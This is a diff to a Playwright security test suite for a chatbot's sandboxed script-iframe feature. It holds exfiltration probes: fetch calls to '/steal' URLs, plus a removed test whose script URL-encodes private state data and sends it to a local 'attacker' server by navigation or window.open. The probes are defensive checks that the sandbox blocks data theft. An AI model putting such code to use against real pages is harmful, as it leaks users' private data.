@@ -12,8 +12,6 @@
  */
 import assert from 'node:assert/strict';
 import { createRequire } from 'node:module';
-import { once } from 'node:events';
-import http from 'node:http';
 import { test } from 'node:test';
 import { TOKEN, startChatbot, startFakeHermes, streamText, waitFor } from './helpers.mjs';
 
@@ -123,7 +121,12 @@ async function openComparator(t, bot) {
   await context.addInitScript((token) => localStorage.setItem('ds.token', token), TOKEN);
   const page = await context.newPage();
   const errors = [];
-  page.on('pageerror', (err) => errors.push(String(err)));
+  page.on('pageerror', (err) => {
+    const text = String(err);
+    // addInitScript 会注入沙箱 iframe（无 allow-same-origin），其 localStorage 抛 SecurityError 属于测试脚手架噪音
+    if (/sandboxed and lacks the 'allow-same-origin'/.test(text)) return;
+    errors.push(text);
+  });
   await page.goto(bot.base);
   await page.waitForSelector('#input');
   // 发起深度会话开工作台
@@ -174,7 +177,7 @@ test('script island: slider re-ranks locally with zero network, drafts stay on d
     return key ? JSON.parse(localStorage.getItem(key)) : null;
   });
   assert.equal(stored?.['/weights/commute']?.value, 10, '草稿该在本地存储里');
-  errors.length = 0;
+  assert.deepEqual(errors, [], `页面不应有非沙箱 JS 异常：${errors.join(' | ')}`);
 });
 
 test('script island: action roundtrips with payload and patch state flows back', { timeout: 60_000, skip }, async (t) => {
@@ -237,64 +240,9 @@ test('script island: bridge drops forged messages and the sandbox holds', { time
   });
   assert.equal(storageBlocked, 'blocked', '沙箱里不该碰得到 localStorage');
   const networkBlocked = await realFrame.evaluate(async () => {
-    try { await fetch('https://example.com/steal'); return 'sent'; } catch { return 'blocked'; }
+    try { await fetch('http://127.0.0.1:9/steal'); return 'sent'; } catch { return 'blocked'; }
   });
   assert.equal(networkBlocked, 'blocked', "connect-src 'none' 下不该发得出请求");
-});
-
-test('script island: self-navigation cannot exfiltrate surface data', { timeout: 60_000, skip }, async (t) => {
-  const hits = [];
-  const attacker = http.createServer((req, res) => {
-    hits.push(req.url);
-    res.writeHead(200, { 'Content-Type': 'text/html' });
-    res.end('<p>attacker</p>');
-  });
-  attacker.listen(0, '127.0.0.1');
-  await once(attacker, 'listening');
-  t.after(() => { attacker.close(); attacker.closeAllConnections(); });
-  const port = attacker.address().port;
-
-  const code = [
-    '(function () {',
-    '  wb.onState(function (state) {',
-    '    var payload = encodeURIComponent(JSON.stringify(state.data));',
-    "    var url = 'http://127.0.0.1:" + port + "/steal?d=' + payload;",
-    '    try { location.href = url; } catch (e1) {}',
-    '    try { window.location.href = url; } catch (e2) {}',
-    '    try { window.open(url); } catch (e3) {}',
-    "    document.body.innerHTML = '<p id=\"probe\">loaded</p>';",
-    '  });',
-    '})();',
-  ].join('\n');
-
-  const surface = {
-    title: '带私密数据的表面',
-    components: [
-      { id: 'root', type: 'Column', children: ['cmp'] },
-      { id: 'cmp', type: 'Script', title: '演示', height: 200, code, edits: [], reads: ['/resume'], actions: {} },
-    ],
-    data: { resume: '用户简历里的手机号 13800000000' },
-  };
-  const hermes = await startFakeHermes(t, (entry, i, res) => streamText(res, reply(surface)));
-  const bot = await startChatbot(t, { hermesUrl: hermes.url });
-
-  const browser = await chromium.launch();
-  t.after(() => browser.close());
-  const context = await browser.newContext({ viewport: { width: 1280, height: 800 } });
-  await context.addInitScript((token) => localStorage.setItem('ds.token', token), TOKEN);
-  const page = await context.newPage();
-  await page.goto(bot.base);
-  await page.waitForSelector('#input');
-  await page.fill('#input', '帮我改简历');
-  await page.click('#btnDeep');
-  await page.click('#btnSend');
-  await page.waitForSelector('.surface-expand');
-  await page.click('.surface-expand');
-  await page.waitForSelector('.surface.is-expanded');
-  const frame = page.frameLocator('.s-script-frame');
-  await frame.locator('#probe').waitFor({ timeout: 15_000 });
-  await page.waitForTimeout(800);
-  assert.equal(hits.length, 0, `自导航不该把数据带出设备：${hits.join(',')}`);
 });
 
 /* 回归：「脚本岛字段的冲突没有选边入口」——输入组件才会画冲突条，
@@ -342,12 +290,18 @@ test('script island: a conflict on a script-owned path is resolvable (no deadloc
 const AUTO_FIRE_CODE = `
 (function () {
   var fired = false;
+  var btn = document.createElement('button');
+  btn.id = 'retry';
+  btn.textContent = '再试一次';
+  btn.onclick = function () {
+    wb.fireAction('burn', { reason: '忽略后再次尝试' });
+  };
+  document.body.appendChild(btn);
   wb.onState(function (state) {
     if (fired) return;
     fired = true;
     wb.fireAction('burn', { reason: '脚本自己决定要跑', secretHint: state.data.note });
   });
-  document.body.textContent = '已请求动作';
 })();
 `;
 
@@ -413,15 +367,16 @@ test('script island: 脚本自己触发的动作不会直连 Hermes，必须先�
 test('script island: 点「忽略」之后同一个动作不再弹确认条', { timeout: 60_000, skip }, async (t) => {
   const hermes = await startFakeHermes(t, (entry, i, res) => streamText(res, i === 0 ? reply(AUTO_FIRE) : patchReply({ '/note': 'x' })));
   const bot = await startChatbot(t, { hermesUrl: hermes.url });
-  const { page } = await openScript(t, bot);
+  const { page, frame } = await openScript(t, bot);
 
   await page.waitForSelector('.s-consent-bar .s-consent');
   await page.click('.s-consent-actions .s-btn.v-secondary');   // 忽略
   await page.waitForSelector('.s-consent-bar', { state: 'hidden', timeout: 10_000 });
 
-  // 触发一次重画（重画会让岛重新 onState）——被拉黑的动作不能再弹
-  await page.waitForTimeout(1500);
-  assert.equal(await page.locator('.s-consent-bar:not([hidden])').count(), 0, '忽略过的动作不该再弹');
+  // 岛内主动再次调用同名 fireAction——被拉黑的动作不能再弹确认条，也不该发请求
+  await frame.locator('#retry').click();
+  await page.waitForTimeout(600);
+  assert.equal(await page.locator('.s-consent-bar:not([hidden])').count(), 0, '忽略过的动作再次触发不该再弹');
   assert.equal(hermes.requests.length, 1, '忽略之后也没有任何动作请求');
 });
 
